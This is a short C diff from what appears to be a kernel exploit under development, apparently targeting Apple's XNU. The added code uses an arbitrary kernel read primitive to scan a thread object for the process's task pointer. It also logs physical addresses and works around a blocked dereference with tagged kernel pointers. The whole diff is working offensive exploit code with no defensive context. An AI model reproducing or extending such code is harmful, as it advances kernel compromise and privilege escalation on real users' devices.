@@ -5086,6 +5086,31 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                (unsigned long long)troRaw, (unsigned long long)troTask,
                (unsigned long long)selfTask, match);
         fflush(stdout);
+        // #155: device 14:07 proved the raw stored deref works
+        // (troRaw returned, canonical form) -- tro+0x28 deref is
+        // funnel-refused. Validate ownership through the thread
+        // element itself instead: scan qwords for plain==selfTask
+        // (candidate thread->task field). All reads present the
+        // raw stored base (uniform element tag); no canonical
+        // deref, no RO seeding. tro PA/pageoff logged to confirm
+        // tro element identity (tro zone elem=64 hdr=0).
+        uint64_t troPA = 0;
+        int troPAok = troRaw ? (rc_pa_for_canon(troRaw, &troPA) ? 1 : 0) : 0;
+        printf("[td] shP2 s=%d troPAok=%d troPA=%llx troPageoff=%llx\n",
+               si, troPAok, (unsigned long long)troPA,
+               (unsigned long long)(troPA & 0x3fffULL));
+        fflush(stdout);
+        int taskHits = 0;
+        for (uint32_t toff = 0; toff + 8 <= krw_thread_zone_elemsize; toff += 8) {
+            uint64_t v = kread64(sp->raw + toff);
+            if (v && selfTask &&
+                rc_plain_kernel_ptr(v) == rc_plain_kernel_ptr(selfTask)) {
+                printf("[td] shP3 s=%d taskFieldOff=%x val=%llx\n",
+                       si, toff, (unsigned long long)v);
+                fflush(stdout);
+                if (++taskHits >= 4) break;
+            }
+        }
         usleep(30000);
     }
     int matchCnt[2][3] = {{0}};
